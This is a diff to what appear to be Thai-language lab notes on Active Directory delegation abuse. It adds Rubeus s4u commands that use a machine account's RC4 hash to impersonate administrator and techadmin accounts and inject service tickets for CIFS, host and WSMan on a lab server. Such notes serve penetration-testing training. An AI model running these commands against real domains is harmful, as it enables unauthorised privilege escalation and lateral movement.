@@ -34,7 +34,11 @@ Get-DomainRBCD -Identity mgmtsrv.tech.corp
 ```
 
 ```powershell
-.\Loader.exe -path .\Rubeus.exe -args s4u /user:studvm$ /rc4:0e65a4eff8a8baed729b06287619e45d /msdsspn:http/mgmtsrv$ /impersonateuser:administrator /ptt
+.\Loader.exe -path .\Rubeus.exe -args s4u /user:studvm$ /rc4:0e65a4eff8a8baed729b06287619e45d /msdsspn:http/mgmtsrv$ /impersonateuser:administrator /ptt /luid:0x10e9f4
+```
+
+```powershell
+.\Rubeus.exe s4u /user:studvm$ /rc4:0e65a4eff8a8baed729b06287619e45d /impersonateuser:techadmin /msdsspn:cifs/mgmtsrv.tech.corp /altservice:host,wsman,cifs /domain:tech.corp /dc:tech-dc.tech.corp /ptt /luid:0x11c990
 ```
 
 ## ✅ ผลลัพธ์ที่ได้ (What You Get)
